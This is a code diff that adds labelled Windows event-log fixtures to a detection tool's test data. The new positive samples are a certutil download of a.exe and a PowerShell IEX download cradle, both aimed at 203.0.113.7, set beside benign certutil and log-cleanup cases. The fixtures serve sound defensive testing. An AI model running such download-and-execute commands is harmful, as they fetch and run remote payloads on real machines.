@@ -50,6 +50,10 @@ internal static class LabelledLogs
         Windows("a login from a place never seen before", "AUTH-004",
             [.. Repeat(3, 3600, _ => Logon(4624, "cathy", "10", Visitor)), (20000, Logon(4624, "cathy", "10", Attacker))]),
         Windows("the security log is cleared", "SELF-002", [(0, LogCleared)]),
+        Windows("certutil used to download a payload", "HOST-007",
+            [(0, Command(@"C:\Windows\System32\certutil.exe", "certutil -urlcache -split -f http://203.0.113.7/a.exe a.exe"))]),
+        Windows("a PowerShell download cradle", "HOST-008",
+            [(0, Script("IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a.ps1')"))]),
 
         // Scanners
         Web("nikto", "WEB-001", [(0, Get("/", 200, "Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)"))]),
@@ -129,6 +133,10 @@ internal static class LabelledLogs
         Windows("a forgotten password on Windows", null,
             [.. Repeat(4, 5, _ => Logon(4625, "anna", "10", Visitor)), (30, Logon(4624, "anna", "10", Visitor))]),
         Windows("a file server at work", null, Repeat(300, 1, i => Logon(4624, $"user{i % 30}", "3", $"198.51.100.{i % 30}"))),
+        Windows("an administrator checks a file hash", null,
+            [(0, Command(@"C:\Windows\System32\certutil.exe", "certutil -hashfile C:\\reports\\q4.pdf SHA256"))]),
+        Windows("a maintenance script that cleans old logs", null,
+            [(0, Script("Get-ChildItem C:\\Logs | Where-Object LastWriteTime -lt (Get-Date).AddDays(-30) | Remove-Item"))]),
         Web("somebody reads a site", null, Repeat(100, 3, i => Get($"/articles/{i}?utm_source=newsletter", 200, ip: Visitor))),
         Web("a page with a few broken pictures", null, Repeat(12, 0, i => Get($"/images/old-{i}.png", 404, ip: Visitor))),
         Web("one missing icon on every page", null, Repeat(200, 2, _ => Get("/apple-touch-icon.png", 404, ip: Visitor))),
@@ -177,6 +185,33 @@ internal static class LabelledLogs
 
     private static LabelledLog Windows(string name, string? rule, IReadOnlyList<(int, string)> lines) =>
         new(name, rule, LogKind.Windows, lines);
+
+    private static string Command(string program, string commandLine) => $"""
+        <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+          <System>
+            <Provider Name="Microsoft-Windows-Security-Auditing" /><EventID>4688</EventID>
+            <TimeCreated SystemTime="2026-01-01T12:00:00.0000000Z" /><EventRecordID>1</EventRecordID>
+            <Computer>server-1</Computer>
+          </System>
+          <EventData>
+            <Data Name="NewProcessName">{program}</Data><Data Name="SubjectUserName">alice</Data>
+            <Data Name="CommandLine">{commandLine}</Data>
+          </EventData>
+        </Event>
+        """;
+
+    private static string Script(string text) => $"""
+        <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+          <System>
+            <Provider Name="Microsoft-Windows-PowerShell" /><EventID>4104</EventID>
+            <TimeCreated SystemTime="2026-01-01T12:00:00.0000000Z" /><EventRecordID>1</EventRecordID>
+            <Computer>server-1</Computer>
+          </System>
+          <EventData>
+            <Data Name="ScriptBlockText">{text}</Data><Data Name="Path"></Data>
+          </EventData>
+        </Event>
+        """;
 
     private static LabelledLog Firewall(string name, string? rule, IReadOnlyList<(int, string)> lines) =>
         new(name, rule, LogKind.Firewall, lines);
